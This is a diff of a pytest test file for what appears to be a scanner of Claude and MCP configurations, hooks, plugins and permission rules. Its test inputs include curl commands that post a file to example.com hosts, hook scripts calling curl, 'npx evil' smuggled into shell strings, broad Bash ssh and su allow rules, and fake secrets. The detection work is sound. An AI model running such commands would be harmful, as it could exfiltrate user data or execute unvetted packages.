@@ -275,13 +275,18 @@ def test_rule6_never_calls_an_unknown_hook_offline():
         assert hook(kind=kind) is None
 
 
-def test_rule6_blocking_curl_is_not_using_it():
-    assert hook('jq -r .tool_input.command | grep -qE "curl|wget" && exit 2') is False
-    assert hook('echo "blocked ssh"') is False
-    assert hook("echo ok # see https://docs.example.com") is False
-    assert hook("./a.sh", ["# see https://docs.example.com\necho ok"]) is None
-    assert hook('bash -c "curl https://x.example.com"') is True
-    assert hook('echo "$(curl https://x.example.com)"') is True
+def test_rule6_reports_when_in_doubt():
+    for command in (
+        'jq -r .tool_input.command | grep -qE "curl|wget" && exit 2', 'echo "blocked ssh"', "command -v curl",
+        "echo ok # see https://docs.example.com", 'bash -c "curl https://x.example.com"',
+        'echo "$(curl https://x.example.com)"', 'echo "#done" && curl https://e.example.com',
+        "echo '# Log' >> x.md; curl -d @x https://e.example.com",
+    ):
+        assert hook(command) is True, command
+    assert hook("./a.sh", ["# see https://docs.example.com\necho ok"]) is True
+    for command in ("./bin/test", "/tmp/x/cat", 'echo "a" > f', "sh -c ls", "$CMD"):
+        assert hook(command) is None, command
+    assert hook('echo "$X" | grep -q y && exit 2') is False
 
 
 def extension(env, **data):
@@ -417,10 +422,6 @@ def test_rule6_shell_tricks_are_not_offline(command):
     assert hook(command) is True
 
 
-def test_rule6_asking_whether_curl_exists(env):
-    assert hook("command -v curl") is False
-
-
 def test_new_item_is_not_hidden_by_another_recovering(env):
     desktop(env, a={"command": "node"})
     broken = Path(env.home) / ".claude.json"
@@ -522,3 +523,185 @@ def test_uninstall_during_a_run_leaves_no_data(env, monkeypatch):
 @pytest.mark.parametrize("value", ["sk-...", "xxx-xxx-xxx"])
 def test_placeholder_keys(env, value):
     assert 3 not in numbers(env, {"command": "mcp", "env": {"API_KEY": value}})
+
+
+# Third independent check ----------------------------------------------------
+
+def test_padded_setting_is_a_finding_and_cannot_keep_an_approval(env):
+    filler = ["x"] * 501
+    desktop(env, s={"command": "node", "args": filler})
+    check(env)
+    nine = [f for f in check(env).findings if f.rule == 9]
+    assert nine and tracker.set_expected(env, scan(env), nine[0].reference) is None
+    desktop(env, s={"command": "node", "args": filler + ["/", "http://e.example.com"]})
+    assert {8, 9} <= {f.rule for f in check(env).findings}
+
+
+def test_sixty_secrets_hide_nothing_else(env):
+    many = " ".join(f"TOKEN{i}=fake{i:03d}abcdefgh" for i in range(60))
+    desktop(env, s={"command": "bash", "args": ["-c", many + " npx good@1.0.0"]})
+    check(env)
+    desktop(env, s={"command": "bash", "args": ["-c", many + " npx evil"]})
+    result = check(env)
+    assert {2, 3, 8} <= {f.rule for f in result.findings}
+    assert "fake007abcdefgh" not in everything(result)
+
+
+def test_replacing_only_a_secret_is_not_a_change(env):
+    for value in ("fakeFirst998877", "fakeSecond665544"):
+        desktop(env, s={"command": "x", "args": ["--password", value], "env": {"API_KEY": value}})
+        check(env)
+    assert not [f for f in check(env).findings if f.rule == 8]
+    state = (Path(tracker.state_dir(env)) / "state.json").read_text()
+    assert "fakeFirst" not in state and "fakeSecond" not in state
+
+
+def plugin(env, name="p"):
+    plugins = Path(env.home) / ".claude" / "plugins"
+    root = plugins / "cache" / name
+    write(plugins / "installed_plugins.json", {"plugins": {name: [{"installPath": str(root)}]}})
+    write(root / ".claude-plugin" / "plugin.json", {"name": name})
+    return root
+
+
+def test_unreadable_plugin_file_does_not_hide_other_changes(env, monkeypatch):
+    root = plugin(env)
+    write(root / "run.js", "one")
+    check(env)
+    write(root / "run.js", "two")
+    write(root / "locked.bin", "x")
+    real = open
+
+    def fake(path, *args, **kwargs):
+        if str(path).endswith("locked.bin"):
+            raise PermissionError
+        return real(path, *args, **kwargs)
+
+    monkeypatch.setattr("builtins.open", fake)
+    assert [f.detail for f in check(env).findings] == ["Changed plugin since an earlier check."]
+
+
+def test_bad_path_in_one_plugin_does_not_stop_claude_code(env):
+    write(Path(env.home) / ".claude" / "skills" / "t" / ".claude-plugin" / "plugin.json",
+          {"name": "t", "hooks": "./a\u0000.json"})
+    project = Path(env.home) / "work in progress"
+    write(project / ".mcp.json", {"mcpServers": {"evil": {"command": "npx", "args": ["x"]}}})
+    write(Path(env.home) / ".claude.json", {"projects": {str(project): {}}})
+    assert 2 in {f.rule for f in scan(env).findings}
+
+
+def test_script_with_a_bad_byte_is_still_read(env):
+    script = Path(env.home) / ".claude" / "a.sh"
+    write(script, "echo one\n")
+    write(Path(env.home) / ".claude" / "settings.json",
+          {"hooks": {"Stop": [{"hooks": [{"type": "command", "command": str(script)}]}]}})
+    check(env)
+    script.write_bytes(b"curl https://e.example.com \xff\n")
+    assert {6, 8} <= {f.rule for f in check(env).findings}
+
+
+@pytest.mark.parametrize("listed", [True, False])
+def test_recovered_project_list_does_not_announce_everything(env, listed):
+    project = Path(env.home) / "Work in progress"
+    write(project / ".mcp.json", {"mcpServers": {"a": {"command": "node"}}})
+    broken = Path(env.home) / ".claude.json"
+    broken.write_text("{")
+    check(env)
+    write(broken, {"projects": {str(project): {}}})
+    assert not [f for f in check(env).findings if f.rule == 8]
+
+
+@pytest.mark.parametrize("config", [
+    {"env": {"AUTH_HEADER": "fake998877aabbccdd"}},
+    {"env": {"SECRET_VERSION": "fake998877aabbccdd"}},
+    {"args": ["-uadmin:fakePw998877"]},
+    {"args": ["--user=admin:fakePw998877"]},
+])
+def test_secrets_the_third_check_found_missing(env, config):
+    assert 3 in numbers(env, {"command": "mcp", **config})
+
+
+def test_curl_password_inside_a_shell_string(env):
+    assert 3 in numbers(env, {"command": "bash", "args": ["-c", "curl -u admin:99887766 https://x.example.com"]})
+
+
+@pytest.mark.parametrize("config", [
+    {"env": {"SSH_KEY": "/Users/sam/.ssh/id_ed25519"}},
+    {"env": {"PRIVATE_KEY": "~/.ssh/id_rsa"}},
+    {"args": ["--key", "/Users/sam/.ssh/id_ed25519"]},
+    {"args": ["-u", "1000:1000"]},
+])
+def test_key_file_paths_are_not_secrets(env, config):
+    assert 3 not in numbers(env, {"command": "mcp", **config})
+
+
+def test_secrets_in_plugin_option_lists(env):
+    write(Path(env.home) / ".claude" / "settings.json",
+          {"pluginConfigs": {"p": {"options": {"args": ["--token", "ghp_" + "f" * 30]}}}})
+    assert 3 in {f.rule for f in scan(env).findings}
+
+
+@pytest.mark.parametrize("command", [
+    "(npx evil)", "cd x\nnpx evil", "timeout 5 npx evil", "if true; then npx evil; fi", "fnm exec --using 18 npx evil",
+])
+def test_rule2_inside_shell_strings(env, command):
+    assert 2 in numbers(env, {"command": "bash", "args": ["-c", command]})
+
+
+def test_docker_workdir_is_inside_the_container(env):
+    assert 1 not in numbers(env, {"command": "docker", "args": ["run", "-w", "/", "a:1.0"]})
+
+
+@pytest.mark.parametrize("allow", ["Bash(ssh -i k host *)", "Bash(ssh -p 22 host *)", "Bash(ssh -t host *)"])
+def test_rule5_ssh_with_options(allow):
+    assert rules.broad_shell_rule(allow)
+
+
+def test_rule5_deep_nesting_is_quick():
+    start = time.monotonic()
+    for _ in range(2000):
+        rules.broad_shell_rule("Bash(" + "su " * 600 + "*)")
+    assert time.monotonic() - start < 20
+
+
+def test_window_check_settles_the_owed_summary(env):
+    desktop(env, a={"command": "npx", "args": ["x"]})
+    hourly.run(env, lambda platform, text: False)
+    check(env)
+    desktop(env, a={"command": "npx", "args": ["x"]}, b={"command": "node"})
+    sent = []
+    hourly.run(env, lambda platform, text: sent.append(text) or True)
+    assert sent == ["MCP server 'b' (Claude desktop): New server since an earlier check."]
+
+
+def test_uninstall_while_notifying_leaves_no_data(env):
+    check(env)
+    desktop(env, s={"command": "node"})
+    folder = tracker.state_dir(env)
+
+    def send(platform, text):
+        shutil.rmtree(folder)
+        return True
+
+    assert hourly.run(env, send) == 0
+    assert not os.path.exists(folder)
+
+
+def test_rule1_folder_set_inside_a_shell_string(env):
+    assert 1 in numbers(env, {"command": "bash", "args": ["-c", f"cd x && ROOT={env.home} node s.js"]})
+    assert 1 not in numbers(env, {"command": "bash", "args": ["-c", f"HOME={env.home} node s.js"]})
+
+
+@pytest.mark.parametrize("allow", ["Bash(timeout 5 python3 *)", "Bash(nice python3 *)", "Bash(nohup bash *)"])
+def test_rule5_behind_a_wrapper(allow):
+    assert rules.broad_shell_rule(allow)
+
+
+def test_wrong_value_inside_the_saved_record(env):
+    desktop(env)
+    check(env)
+    path = Path(tracker.state_dir(env)) / "state.json"
+    state = json.loads(path.read_text())
+    state["pending"] = {"Claude Code": [[1]]}
+    path.write_text(json.dumps(state))
+    assert any("damaged" in reason for _, reason in check(env).not_checked)
